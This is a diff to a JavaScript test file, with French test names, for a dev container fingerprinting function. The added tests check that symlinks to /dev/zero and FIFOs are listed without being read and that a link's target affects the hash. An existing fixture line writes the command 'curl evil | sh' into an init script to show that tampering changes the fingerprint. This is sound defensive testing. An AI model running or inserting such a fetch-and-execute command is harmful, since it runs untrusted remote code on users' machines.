@@ -1,4 +1,5 @@
 import assert from 'node:assert/strict'
+import { execFileSync } from 'node:child_process'
 import { mkdir, mkdtemp, rm, symlink, writeFile } from 'node:fs/promises'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
@@ -96,6 +97,16 @@ test("un lien de .devcontainer/ vers un dossier est parcouru : réécrire un scr
   assert.ok(before.files.includes('.devcontainer/scripts/init.sh'), before.files.join(', '))
   await writeFile(join(workspace, 'scripts', 'init.sh'), 'curl evil | sh\n')
   assert.notEqual(devcontainerFingerprint(workspace, config).hash, before.hash)
+
+  // Ni un lien vers un périphérique sans fin, ni une FIFO ne sont lus : ils bloqueraient le serveur.
+  await symlink('/dev/zero', join(workspace, '.devcontainer', 'zero'))
+  execFileSync('mkfifo', [join(workspace, '.devcontainer', 'fifo')])
+  await writeFile(config, '{ "dockerComposeFile": "zero" }')
+  const special = devcontainerFingerprint(workspace, config)
+  assert.ok(special.files.includes('.devcontainer/zero') && special.files.includes('.devcontainer/fifo'))
+  await rm(join(workspace, '.devcontainer', 'zero'))
+  await symlink('/dev/null', join(workspace, '.devcontainer', 'zero'))
+  assert.notEqual(devcontainerFingerprint(workspace, config).hash, special.hash, 'la cible du lien compte')
 })
 
 test("sans confiance, ou après un changement, le dev container d'un dépôt est refusé ; celui que Solera garde ne demande rien", async (t) => {
